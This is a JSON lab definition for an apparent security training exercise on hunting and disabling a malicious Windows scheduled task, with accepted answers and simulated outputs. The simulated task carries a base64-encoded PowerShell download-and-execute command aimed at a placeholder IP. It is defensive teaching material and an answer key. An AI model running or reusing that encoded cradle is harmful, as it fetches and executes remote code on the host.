@@ -1,0 +1,176 @@
+{
+  "$schema": "../schema/lab.schema.json",
+  "schema": "sparkquill.lab/1",
+  "id": "windows-task-scheduler",
+  "title": "Windows: Task Scheduler from PowerShell",
+  "description": "Hunt a malicious scheduled task with the ScheduledTasks cmdlets and schtasks, disable it, then create a proper backup task.",
+  "tags": [
+    "windows",
+    "powershell",
+    "scheduled-tasks",
+    "persistence"
+  ],
+  "platform": "windows",
+  "shell": "powershell",
+  "difficulty": "intermediate",
+  "host": "FS-02",
+  "user": "admin",
+  "cwd": "C:\\Windows\\system32",
+  "timeLimit": 720,
+  "briefing": "Windows runs scheduled jobs with Task Scheduler. From an elevated PowerShell:\n\n  Get-ScheduledTask                                  every task (-TaskPath \\ for the root folder)\n  Get-ScheduledTask -TaskName X | Select-Object -ExpandProperty Actions\n  Get-ScheduledTaskInfo -TaskName X                  last run, next run, last result\n  schtasks /query /tn X /v /fo LIST                  the classic tool, same data\n  Export-ScheduledTask -TaskName X                   the task as XML\n  Disable-ScheduledTask -TaskName X                  stop it running (keep it for evidence)\n\nCreating a task takes three steps: an action, a trigger, then register:\n  $a = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument '-File C:\\Scripts\\backup.ps1'\n  $t = New-ScheduledTaskTrigger -Daily -At 2am\n  Register-ScheduledTask -TaskName NightlyBackup -Action $a -Trigger $t\n\nAttackers like tasks in the root folder (\\) with names that look like Windows. Find one.",
+  "objectives": [
+    {
+      "id": "root",
+      "task": "List the tasks in the root task folder (\\).",
+      "hint": "Get-ScheduledTask -TaskPath \\",
+      "accept": [
+        "Get-ScheduledTask -TaskPath \\",
+        "Get-ScheduledTask -TaskPath '\\'",
+        "Get-ScheduledTask -TaskPath \"\\\"",
+        "Get-ScheduledTask | Where-Object TaskPath -eq '\\'",
+        "Get-ScheduledTask | Where-Object TaskPath -eq \"\\\""
+      ],
+      "match": "code",
+      "caseSensitive": false,
+      "output": "TaskPath                                       TaskName                          State\n--------                                       --------                          -----\n\\                                              GoogleUpdateTaskMachineCore       Ready\n\\                                              MicrosoftEdgeUpdateTaskMachineUA  Ready\n\\                                              OneDrive Reporting Task-S-1-5-21  Ready\n\\                                              WinSvcHelper                      Ready",
+      "explanation": "Real Windows tasks live under \\Microsoft\\Windows\\. WinSvcHelper in the root folder is worth a look."
+    },
+    {
+      "id": "actions",
+      "task": "Show what WinSvcHelper runs (its Actions).",
+      "hint": "Get-ScheduledTask -TaskName WinSvcHelper | Select-Object -ExpandProperty Actions",
+      "accept": [
+        "Get-ScheduledTask -TaskName WinSvcHelper | Select-Object -ExpandProperty Actions",
+        "(Get-ScheduledTask -TaskName WinSvcHelper).Actions",
+        "(Get-ScheduledTask WinSvcHelper).Actions",
+        "Get-ScheduledTask WinSvcHelper | Select-Object -ExpandProperty Actions",
+        "Get-ScheduledTask -TaskName WinSvcHelper | Select -ExpandProperty Actions"
+      ],
+      "match": "code",
+      "caseSensitive": false,
+      "output": "Id               :\nArguments        : -nop -w hidden -enc cG93ZXJzaGVsbCAtbm9wIC13IGhpZGRlbiAtYyBpd3IgaHR0cDovLzE5OC41MS4xMDAuMjMvYS5wczF8aWV4\nExecute          : powershell.exe\nWorkingDirectory :\nPSComputerName   :",
+      "explanation": "A hidden PowerShell window with an encoded command (-enc is base64 of UTF-16 text). Decode it in an isolated tool, never by running it."
+    },
+    {
+      "id": "info",
+      "task": "See when WinSvcHelper last ran and when it runs next.",
+      "hint": "Get-ScheduledTaskInfo -TaskName WinSvcHelper",
+      "accept": [
+        "Get-ScheduledTaskInfo -TaskName WinSvcHelper",
+        "Get-ScheduledTaskInfo WinSvcHelper",
+        "Get-ScheduledTask -TaskName WinSvcHelper | Get-ScheduledTaskInfo"
+      ],
+      "match": "code",
+      "caseSensitive": false,
+      "output": "LastRunTime        : 20/12/2026 13:45:00\nLastTaskResult     : 0\nNextRunTime        : 20/12/2026 14:15:00\nNumberOfMissedRuns : 0\nTaskName           : WinSvcHelper\nTaskPath           : \\\nPSComputerName     :"
+    },
+    {
+      "id": "schtasks",
+      "task": "Get the full details with schtasks, including the account it runs as.",
+      "hint": "schtasks /query /tn WinSvcHelper /v /fo LIST",
+      "accept": [
+        "schtasks /query /tn WinSvcHelper /v /fo LIST",
+        "schtasks /query /tn WinSvcHelper /fo LIST /v",
+        "schtasks /query /v /fo LIST /tn WinSvcHelper",
+        "schtasks /query /tn \\WinSvcHelper /v /fo LIST"
+      ],
+      "output": "Folder: \\\nHostName:                             FS-02\nTaskName:                             \\WinSvcHelper\nNext Run Time:                        20/12/2026 14:15:00\nStatus:                               Ready\nLogon Mode:                           Interactive/Background\nLast Run Time:                        20/12/2026 13:45:00\nLast Result:                          0\nAuthor:                               FS-02\\svc_backup\nTask To Run:                          powershell.exe -nop -w hidden -enc cG93ZXJzaGVsbCAtbm9wIC13...\nRun As User:                          SYSTEM\nSchedule Type:                        One Time Only, Minute\nRepeat: Every:                        0 Hour(s), 30 Minute(s)\nStart Date:                           19/12/2026",
+      "explanation": "Runs as SYSTEM every 30 minutes, created by svc_backup: that account is probably compromised too."
+    },
+    {
+      "id": "export",
+      "task": "Export WinSvcHelper as XML for your evidence notes.",
+      "hint": "Export-ScheduledTask -TaskName WinSvcHelper",
+      "accept": [
+        "Export-ScheduledTask -TaskName WinSvcHelper",
+        "Export-ScheduledTask WinSvcHelper",
+        "Export-ScheduledTask -TaskName WinSvcHelper > C:\\IR\\WinSvcHelper.xml",
+        "Export-ScheduledTask -TaskName WinSvcHelper | Out-File C:\\IR\\WinSvcHelper.xml"
+      ],
+      "match": "code",
+      "caseSensitive": false,
+      "output": "<?xml version=\"1.0\" encoding=\"UTF-16\"?>\n<Task version=\"1.2\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\n  <RegistrationInfo>\n    <Date>2026-12-19T03:14:22</Date>\n    <Author>FS-02\\svc_backup</Author>\n    <URI>\\WinSvcHelper</URI>\n  </RegistrationInfo>\n  <Principals>\n    <Principal id=\"Author\">\n      <UserId>S-1-5-18</UserId>\n      <RunLevel>HighestAvailable</RunLevel>\n    </Principal>\n  </Principals>\n  <Settings>\n    <Hidden>true</Hidden>\n  </Settings>\n  <Actions Context=\"Author\">\n    <Exec>\n      <Command>powershell.exe</Command>\n      <Arguments>-nop -w hidden -enc cG93ZXJzaGVsbCAtbm9wIC13IGhpZGRlbiAtYyBpd3IgaHR0cDovLzE5OC41MS4xMDAuMjMvYS5wczF8aWV4</Arguments>\n    </Exec>\n  </Actions>\n</Task>"
+    },
+    {
+      "id": "disable",
+      "task": "Disable WinSvcHelper (keep it for evidence).",
+      "hint": "Disable-ScheduledTask -TaskName WinSvcHelper",
+      "accept": [
+        "Disable-ScheduledTask -TaskName WinSvcHelper",
+        "Disable-ScheduledTask WinSvcHelper",
+        "Get-ScheduledTask -TaskName WinSvcHelper | Disable-ScheduledTask",
+        "schtasks /change /tn WinSvcHelper /disable"
+      ],
+      "match": "code",
+      "caseSensitive": false,
+      "output": "TaskPath                                       TaskName                          State\n--------                                       --------                          -----\n\\                                              WinSvcHelper                      Disabled"
+    },
+    {
+      "id": "action",
+      "task": "Create an action in $a that runs powershell.exe with -File C:\\Scripts\\backup.ps1.",
+      "hint": "$a = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument '-File C:\\Scripts\\backup.ps1'",
+      "accept": [
+        "\\$(\\w+)\\s*=\\s*New-ScheduledTaskAction\\s+-Execute\\s+(['\\\"]?)powershell(\\.exe)?\\2\\s+-Argument\\s+(['\\\"])-File\\s+C:\\\\Scripts\\\\backup\\.ps1\\4"
+      ],
+      "match": "regex",
+      "explanation": "An assignment prints nothing. Type $a on its own to see the action object."
+    },
+    {
+      "id": "trigger",
+      "task": "Create a trigger in $t for every day at 2 AM.",
+      "hint": "$t = New-ScheduledTaskTrigger -Daily -At 2am",
+      "accept": [
+        "\\$(\\w+)\\s*=\\s*New-ScheduledTaskTrigger\\s+-Daily\\s+-At\\s+(['\\\"]?)(2am|2:00am|2:00\\s?am|02:00|2:00)\\2"
+      ],
+      "match": "regex",
+      "explanation": "Other triggers: -AtStartup, -AtLogOn, -Weekly -DaysOfWeek Monday -At 9am, or -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 30)."
+    },
+    {
+      "id": "register",
+      "task": "Register the task as NightlyBackup with your action and trigger.",
+      "hint": "Register-ScheduledTask -TaskName NightlyBackup -Action $a -Trigger $t",
+      "accept": [
+        "Register-ScheduledTask\\s+(-TaskName\\s+)?(['\\\"]?)NightlyBackup\\2\\s+-Action\\s+\\$\\w+\\s+-Trigger\\s+\\$\\w+(\\s+-User\\s+(['\\\"]?)SYSTEM\\4)?(\\s+-RunLevel\\s+Highest)?",
+        "Register-ScheduledTask\\s+(-TaskName\\s+)?(['\\\"]?)NightlyBackup\\2\\s+-Trigger\\s+\\$\\w+\\s+-Action\\s+\\$\\w+(\\s+-User\\s+(['\\\"]?)SYSTEM\\4)?(\\s+-RunLevel\\s+Highest)?"
+      ],
+      "match": "regex",
+      "output": "TaskPath                                       TaskName                          State\n--------                                       --------                          -----\n\\                                              NightlyBackup                     Ready",
+      "explanation": "Without -User it runs as you, only while you are logged on. Add -User SYSTEM -RunLevel Highest for a server job."
+    }
+  ],
+  "commands": [
+    {
+      "accept": [
+        "Get-ScheduledTask"
+      ],
+      "output": "TaskPath                                       TaskName                          State\n--------                                       --------                          -----\n\\                                              GoogleUpdateTaskMachineCore       Ready\n\\                                              MicrosoftEdgeUpdateTaskMachineUA  Ready\n\\                                              OneDrive Reporting Task-S-1-5-21  Ready\n\\                                              WinSvcHelper                      Ready\n\\Microsoft\\Windows\\.NET Framework\\             .NET Framework NGEN v4.0.30319    Ready\n\\Microsoft\\Windows\\Defrag\\                     ScheduledDefrag                   Ready\n\\Microsoft\\Windows\\UpdateOrchestrator\\         Schedule Scan                     Ready\n[sim] ... 180 more tasks. Narrow it down with -TaskPath."
+    },
+    {
+      "accept": [
+        "schtasks",
+        "schtasks /query"
+      ],
+      "output": "Folder: \\\nTaskName                                 Next Run Time          Status\n======================================== ====================== ===============\nGoogleUpdateTaskMachineCore              21/12/2026 09:12:00    Ready\nMicrosoftEdgeUpdateTaskMachineUA         20/12/2026 14:42:00    Ready\nOneDrive Reporting Task-S-1-5-21         21/12/2026 11:00:00    Ready\nWinSvcHelper                             20/12/2026 14:15:00    Ready\n[sim] ... more folders follow."
+    },
+    {
+      "accept": [
+        "whoami"
+      ],
+      "output": "fs-02\\admin"
+    },
+    {
+      "accept": [
+        "Get-LocalUser svc_backup",
+        "Get-LocalUser -Name svc_backup"
+      ],
+      "output": "Name       Enabled Description\n----       ------- -----------\nsvc_backup True    Backup service account"
+    },
+    {
+      "accept": [
+        "Unregister-ScheduledTask -TaskName WinSvcHelper",
+        "Unregister-ScheduledTask WinSvcHelper"
+      ],
+      "output": "[sim] Deleting it destroys evidence. Disable it first and export the XML; remove it after the investigation."
+    }
+  ]
+}
